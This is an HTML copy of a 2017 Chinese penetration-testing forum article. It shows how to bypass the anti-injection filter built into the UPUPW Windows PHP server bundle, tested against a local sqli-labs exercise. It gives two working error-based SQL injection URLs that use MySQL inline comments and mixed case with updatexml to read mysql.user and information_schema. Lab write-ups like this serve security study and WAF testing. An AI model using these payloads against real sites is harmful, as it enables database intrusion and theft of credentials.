@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：UPUPW注入绕过（php+mysql+apache）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：UPUPW注入绕过（php+mysql+apache）</h1>
+
+<div class="meta">
+
+作者：perl6
+
+<br>
+
+发布时间：2017-07-04 19:16:22
+
+<br>
+
+浏览：6396
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：UPUPW注入绕过（php+mysql+apache）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-07-04 19:16:22</span>
+<span class="meta_comments"><a href="articles-40837.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-11492.html" title="perl6" rel="author" class="article-meta-data"><i class="fa fa-user"></i>perl6</a></span>
+                        <span class="meta_eyes">6396</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>Apache版UPUPW</strong><br>
+<br>
+介绍：<br>
+<br>
+<div class="quote"><blockquote>UPUPW是目前Windows平台下最具特色的Web服务器PHP套件,包括Apache版、Ngix版和Kangle版:Apache/Nginx+PHP+MySQL+phpMyAdmin+Xdebug+Memcached+eAccelerator+ZendGuardLoader/Optimizer+。UPUPW PHP套件省去了您搭建Web服务器PHP环境的复杂程序,下载解压到装有任意Windows系统电脑的非中文目录即可运行。绿色,安全,稳定,高速！UPUPW自身带有waf的功能。</blockquote></div><br>
+
+<br>
+环境:<br>
+<br>
+<div class="quote"><blockquote>Win7<br>
+Sqllibs<br>
+Apache版UPUPW PHP5.6系列</blockquote></div><br>
+
+<br>
+安装好后开启upupw自带的防注入功能:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290149940e76efdf2dfca4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290149940e76efdf2dfca4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290149841573c0fff65770.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290149841573c0fff65770.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+测试select from:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290151531365d104fd0ef7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290151531365d104fd0ef7.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290154f5eb285081e148e6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290154f5eb285081e148e6.png" class="size-full visible animated" width="480px"></a></div><br>
+利用内联即可。<br>
+<br>
+即然select from 能绕， 那我们就可以用报错注入。<br>
+<br>
+直接使用updatexml函数测试，upupw没有防注:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170629015752f36afa491b0d26.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170629015752f36afa491b0d26.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+concat也没有挡截：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290157ba16ba0a45992162.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290157ba16ba0a45992162.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+select 1:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290158a3ac39501d6bc263.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290158a3ac39501d6bc263.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+利用上面的/*!36000select*/from, 可以这样注：<div id="code0"><pre><code>http://localhost/sqli-labs-master/Less-1/?id=1'&nbsp;&nbsp;and updatexml(1,concat('~',(/*!36000select 1*/ from mysql.user ),'~'),3)-- -</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290200afa3773c0df86f13.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290200afa3773c0df86f13.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+关键是select from, 用内联， 把字段写到/*!36000select&nbsp;&nbsp;*/里。<br>
+后面如果再有防注提示的话， 再用内联， 配合太小写混合即可绕过。<div id="code1"><pre><code>http://localhost/sqli-labs-master/Less-1/?id=1'&nbsp;&nbsp;and updatexml(1,concat('~',(/*!36000select table_name*/ from /*!information_schema*/.tAbleS limit 1),'~'),3)-- -</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706290207378edaf0f56aa600.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706290207378edaf0f56aa600.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11492.html"><span>perl6</span></a><span class="posts">3篇文章</span><span class="posts">36篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
